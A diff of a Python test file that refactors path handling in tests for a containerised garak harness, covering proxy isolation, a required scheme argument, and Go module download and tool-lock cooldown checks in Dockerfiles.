@@ -3117,7 +3117,7 @@ def test_garaks_summary_of_several_handshakes_is_the_one_every_client_gives(gara
 # A proxy named in the environment (Docker adds one from the operator's ~/.docker/config.json "proxies") made requests
 # build its connection from proxy_manager_for, past the pool manager the paced send pins (requests 2.34.2,
 # adapters.HTTPAdapter.get_connection_with_tls_context; sessions.merge_environment_settings adds the environment's proxies
-# even to proxies={}). garak/run now removes every proxy name before garak is imported and passes proxies={} on every send,
+# even to proxies={}). containers/garak/run now removes every proxy name before garak is imported and passes proxies={} on every send,
 # http or https. Failed before: the run dialled the recording proxy.
 class _Recorder:
     def __init__(self):
@@ -3186,7 +3186,7 @@ def test_a_proxy_in_the_environment_is_never_dialled_and_no_proxy_name_reaches_g
     assert seen_env == dict.fromkeys((*names, "no_proxy", "NO_PROXY"))
 
 
-# garak/run requires --scheme (the harness passes "{ai.scheme}" in every mode). Failed before: a
+# containers/garak/run requires --scheme (the harness passes "{ai.scheme}" in every mode). Failed before: a
 # run with none spoke http.
 def test_the_garak_run_script_refuses_a_run_that_names_no_scheme(capsys):
     run = load_garak_run()
@@ -3252,7 +3252,7 @@ def gosumdb_problems(folder: Path, name: str) -> list[str]:
 def gosumdb_copy(tmp_path: Path, name: str, edit=None) -> Path:
     """A copy of the build folder `name`, its Dockerfile changed by `edit`, which must change it."""
     folder = tmp_path / name
-    shutil.copytree(REPO / name, folder, ignore=shutil.ignore_patterns("__pycache__"))
+    shutil.copytree(layout.folder(name, REPO), folder, ignore=shutil.ignore_patterns("__pycache__"))
     if edit is not None:
         text = (folder / "Dockerfile").read_text(encoding="utf-8")
         changed = edit(text)
@@ -3268,8 +3268,8 @@ def _instructions(folder: Path) -> list[str]:
 
 @pytest.mark.parametrize("name", sorted(GOSUMDB))
 def test_each_gosumdb_folder_downloads_once_from_the_proxy_alone_and_holds_go_sum_across_it(name):
-    assert gosumdb_problems(REPO / name, name) == []
-    lines = _instructions(REPO / name)
+    assert gosumdb_problems(layout.folder(name, REPO), name) == []
+    lines = _instructions(layout.folder(name, REPO))
     assert lines.count("RUN go mod download") == 1
     at = lines.index("RUN go mod download")
     # Before it, in its stage: the committed go.sum kept aside, and the module proxy alone as `GOPROXY`.
@@ -3455,7 +3455,7 @@ GO_STAGE_EDITS = {
 @pytest.mark.parametrize("name", sorted(GOSUMDB))
 @pytest.mark.parametrize("edit", sorted(GO_STAGE_EDITS))
 def test_up_to_the_download_the_stage_holds_only_the_lines_a_go_build_needs_there(tmp_path, name, edit):
-    original = (REPO / name / "Dockerfile").read_text(encoding="utf-8")
+    original = (layout.folder(name, REPO) / "Dockerfile").read_text(encoding="utf-8")
     folder = gosumdb_copy(tmp_path, name, GO_STAGE_EDITS[edit])
     added = set((folder / "Dockerfile").read_text(encoding="utf-8").splitlines()) - set(original.splitlines())
     problems = gosumdb_problems(folder, name)
@@ -3487,7 +3487,7 @@ def test_after_the_download_its_stage_sets_none_of_gos_module_settings(tmp_path,
 def test_a_download_stage_with_no_env_line_is_refused_once_for_the_settings_it_leaves_unset(tmp_path, name):
     folder = gosumdb_copy(tmp_path, name, lambda t: _PROXY_ENV.sub("", t, 1))
     problems = [problem for problem in gosumdb_problems(folder, name) if "ENV line" in problem]
-    assert problems == [f"{name}/Dockerfile: before the download its stage holds no ENV line, so nothing sets "
+    assert problems == [f"{layout.place(name)}/Dockerfile: before the download its stage holds no ENV line, so nothing sets "
                         "GOFLAGS, GOTOOLCHAIN, GOPROXY"], problems
 
 
@@ -3534,6 +3534,6 @@ def test_check_tool_locks_reports_a_gosumdb_lock_released_inside_its_cooldown(re
     want = []
     for name in GOSUMDB_FOLDERS:
         tool, days = LOCKED[name], rows[LOCKED[name]].cooldown_days
-        want.append(f"{name}/{supply.LOCK}: {tool} {lock(repo, name)['version']} came out on {today}, under the {days}-day "
+        want.append(f"{layout.place(name)}/{supply.LOCK}: {tool} {lock(repo, name)['version']} came out on {today}, under the {days}-day "
                     f"cooldown its trust row sets; it can be fetched from {today + datetime.timedelta(days=days)}")
     assert errors == want
